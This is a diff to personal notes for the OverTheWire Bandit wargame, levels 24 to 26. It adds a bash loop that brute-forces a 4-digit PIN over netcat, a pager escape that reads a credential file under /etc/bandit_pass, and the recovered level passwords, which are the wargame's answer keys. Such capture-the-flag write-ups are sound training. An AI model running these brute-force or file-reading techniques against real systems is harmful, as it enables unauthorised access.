@@ -330,3 +330,51 @@ cp sp.sh /var/spool/bandit24/
 ls
 "bandit24  ok  sp.sh"
 UoMYTrfrBFHyQXmg6gzctqAwOmw1IohZ
+
+24 > 25
+bandit24@bandit.labs.overthewire.org
+nc localhost 30002
+vim new.sh
+"#!/bin/bash
+ 
+BANDIT24_PASSWORD=UoMYTrfrBFHyQXmg6gzctqAwOmw1IohZ
+LAST_NUM_FILE="/tmp/cm/last"
+LAST_NUM=`cat /tmp/cm/last`
+RESULTS_FILE="/tmp/cm/results"
+MAX_PIN=9999
+SERVICE_HOST="localhost"
+SERVICE_PORT=30002
+ 
+for i in `seq $LAST_NUM $MAX_PIN`;
+do
+        echo $i > $LAST_NUM_FILE
+        echo "Attempting login with PIN $i..."
+        printf "$BANDIT24_PASSWORD %04d\n" $i | nc $SERVICE_HOST $SERVICE_PORT >> $RESULTS_FILE
+        RESULTS=`sort $RESULTS_FILE | uniq -u`
+        if [ ${#RESULTS} -gt 2 ] && [ $i != "1" ]; then
+                echo "PIN is $i"
+                echo $RESULTS
+                exit
+        fi
+done"
+Attempting login with PIN 5667...
+Attempting login with PIN 5668...
+Attempting login with PIN 5669...
+PIN is 5669
+Correct! The password of user bandit25 is uNG9O58gUE7snukf3bvZ0rxhtnjzSGzG
+
+25 > 26
+ssh -i ~/ bandit26@localhost
+grep bandit26 /etc/passwd
+"bandit26:x:11026:11026:bandit level 26:/home/bandit26:/usr/bin/showtext"
+cat /usr/bin/showtext
+"#!/bin/sh
+more ~/text.txt
+exit 0"
+checked "man" manual with code man more
+ssh -i ~/ bandit26@localhost 
+:r /etc/bandit_pass/bandit26
+5czgV9L3Xx8JPOyRbXh6lQbmIOWvPT6Z
+
+
+
